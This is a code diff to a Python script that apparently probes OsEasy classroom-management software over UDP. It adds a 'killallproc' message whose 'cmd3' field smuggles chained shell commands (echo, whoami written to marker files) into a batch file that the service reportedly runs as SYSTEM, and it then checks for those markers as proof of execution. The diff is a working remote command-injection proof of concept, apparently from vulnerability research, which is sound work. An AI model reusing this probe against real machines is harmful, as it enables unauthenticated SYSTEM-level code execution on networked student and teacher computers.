@@ -37,7 +37,7 @@ INJECT = "--inject" in sys.argv
 
 INTEREST = [5039, 5099, 9030, 9002, 9004, 8045, 9003, 9005]
 
-MARKER_NAMES = ["oe_inject_marker.txt"]
+MARKER_NAMES = ["oe_inject_marker.txt", "oe_killproc.txt", "oe_whoami.txt"]
 
 OE_PROC_HINTS = (
     "student.exe", "studentlogic.dll", "teacher.exe", "multiclient.exe",
@@ -320,7 +320,10 @@ def find_markers():
         val = os.environ.get(env)
         if val:
             roots.append(val)
-    roots.append(r"C:\Windows\Temp")
+    roots.append(os.path.join("C:" + os.sep, "Windows", "Temp"))
+    roots.append(os.path.join("C:" + os.sep, "Windows"))
+    roots.append("C:" + os.sep)
+    roots.append(os.path.join("C:" + os.sep, "Windows", "System32"))
     found = []
     for root in roots:
         for name in MARKER_NAMES:
@@ -462,6 +465,29 @@ def probe_mmpc_udp(host, port=9030):
     one("start-teacher", {"type": "start-teacher"})
     one("start-teacher-vender",
         {"type": "start-teacher", "vender_id": "oseasy.mmc.udp"})
+    # ---- killallproc: MMPC writes the JSON value into kill3.bat and runs it ----
+    # If the static trace is right this is SYSTEM-level arbitrary command
+    # execution: the marker files are created by cmd.exe launched as SYSTEM.
+    probe_cmd3 = (
+        'echo KILLPROC_OK> C:\\Windows\\Temp\\oe_killproc.txt'
+        ' & whoami> C:\\Windows\\Temp\\oe_whoami.txt'
+        ' & echo %USERNAME%/%USERDOMAIN%>> C:\\Windows\\Temp\\oe_whoami.txt'
+    )
+    for label, obj in (
+        ("killallproc cmd3", {"type": "killallproc", "cmd3": probe_cmd3}),
+        ("killallproc cmd1+cmd3",
+         {"type": "killallproc", "cmd3": probe_cmd3, "cmd1": probe_cmd3}),
+    ):
+        before = snapshot_procs()
+        res = udp_send_json(host, port, obj)
+        time.sleep(2.0)
+        res["new_procs"] = new_procs(before, snapshot_procs())
+        res["markers_after"] = find_markers()
+        res["label"] = label
+        out["attempts"].append(res)
+        log("mmpc-udp[%s] reply=%r new=%s markers=%s" % (
+            label, res.get("reply_state"), res.get("new_procs"),
+            [m["path"] for m in res["markers_after"]]))
     return out
 
 
@@ -860,6 +886,10 @@ def main():
                 a("        %-20s sent=%r" % (at["label"], at["sent"]))
                 a("            reply_state=%s reply=%r new_procs=%s" % (
                     at.get("reply_state"), at.get("reply"), at.get("new_procs")))
+                if at.get("markers_after"):
+                    a("            MARKERS: %s" % [
+                        (m["path"], m["content"].strip()[:120])
+                        for m in at["markers_after"]])
 
     if ws_results:
         a("")
